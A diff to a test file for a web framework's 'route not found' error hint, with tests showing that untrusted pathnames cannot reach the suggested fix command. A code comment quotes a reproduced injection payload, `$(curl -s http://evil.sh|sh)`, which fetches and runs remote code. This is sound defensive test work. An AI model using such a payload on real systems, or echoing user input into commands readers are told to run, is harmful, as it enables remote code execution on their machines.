@@ -33,7 +33,9 @@ describe('routeNotFound', () => {
     expect(error.code).toBe('X_ROUTE_NOT_FOUND');
     expect(error.cause).toContain('GET');
     expect(error.cause).toContain('/x');
-    expect(error.fix).toBe('x routes --json   # then: x g route /x');
+    expect(error.fix).toBe(
+      'x routes --json   # it names a page left in the wrong folder, with the command that moves it; if it names none: x g route /x',
+    );
     expect(error.docs).toBe(errorDocsUrl(error.code));
   });
 
@@ -56,8 +58,8 @@ describe('routeNotFound', () => {
    * The pathname is whatever an unauthenticated stranger typed, and the `fix:` is a line the
    * framework tells its reader to RUN. Reproduced against the shipped router:
    * `GET /$(curl -s http://evil.sh|sh)` rendered
-   * `fix: x routes --json   # then: x g route /$(curl -s http://evil.sh|sh)`, command
-   * substitution and all, in the terminal of whoever pasted the error they were sent.
+   * `fix: x routes --json   # … x g route /$(curl -s http://evil.sh|sh)`. Behind the `#` a shell
+   * runs none of it; the scaffold command is there to be copied out and run alone, and then it does.
    */
   test('a hostile pathname never reaches the fix line, in any form', () => {
     for (const pathname of [
@@ -90,7 +92,7 @@ describe('routeNotFound', () => {
       expect(fix).toContain('defineApi');
     }
     // A path that only starts with the letters is a page, and keeps the page fix.
-    expect(routeNotFound('GET', '/apiary').fix).toBe('x routes --json   # then: x g route /apiary');
+    expect(routeNotFound('GET', '/apiary').fix).toEndWith(': x g route /apiary');
   });
 
   test('the pathname still travels where a reader needs it — the cause', () => {
